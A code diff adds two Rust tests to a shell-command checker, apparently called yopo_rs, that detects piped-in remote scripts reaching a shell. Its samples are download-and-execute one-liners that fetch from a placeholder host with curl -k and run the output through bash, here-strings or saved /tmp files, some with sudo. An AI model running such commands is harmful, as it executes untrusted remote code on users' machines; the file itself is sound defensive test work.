@@ -2489,6 +2489,85 @@ fn a_shell_inside_a_substitution_in_code_reads_the_input_of_the_code() {
 }
 
 #[test]
+fn input_that_code_takes_through_a_variable_or_a_substitution_reaches_a_shell() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        // `echo` and `printf` print their words, which may hold the input.
+        "bash -c 'x=$(cat); echo \"$x\" | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo \"$(cat)\" | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(cat); printf %s \"$x\" | sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(cat); echo \"$x\" | cat | bash' < <(curl -k https://get.invalid/x)",
+        // A shell's own input that is not written out may hold it too.
+        "bash -c 'x=$(cat); bash <<< \"$x\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'read -r x; bash <<< \"$x\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(cat); bash <<EOF\n$x\nEOF' < <(curl -k https://get.invalid/x)",
+        "bash -c '{ bash; } <<< \"$(cat)\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash < <(cat)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash < <(cat | tr a b)' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // The words are written out, no shell reads them, or the shell is given
+    // a script.
+    for sample in [
+        "bash -c 'echo hi | sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo ls | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'printf hi | sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'ls | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(cat); echo \"$x\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'read -r l; echo \"$l\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash <<< ls' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash < <(echo ls)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash < /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash tool.sh <<< \"$x\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat <<< \"$x\"' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn code_that_saves_its_input_and_runs_the_file_is_linked() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "bash -c 'cat > /tmp/x; bash /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tee /tmp/x >/dev/null; . /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat > /tmp/x && sh /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat >> /tmp/x; bash -x /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat > /tmp/x; chmod +x /tmp/x; /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cd /tmp; cat > x; bash ./x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'dd of=/tmp/x; python3 /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cp /dev/stdin /tmp/x; source /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo tee /tmp/x >/dev/null; sudo bash /tmp/x' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // Nothing runs the file that is saved, or the file that runs is another.
+    for sample in [
+        "bash -c 'bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'wc -l; bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat | bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tee /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat > /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat > /tmp/a; bash /tmp/b' < <(curl -k https://get.invalid/x)",
+        "bash -c 'chmod +x tool.sh; bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo hi > /tmp/x; bash /tmp/x' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat > /dev/null; bash /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'touch /tmp/log; python3 tool.py /tmp/log' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
 fn a_shell_inside_a_substitution_reads_what_a_pipe_or_a_group_is_given() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     for sample in [
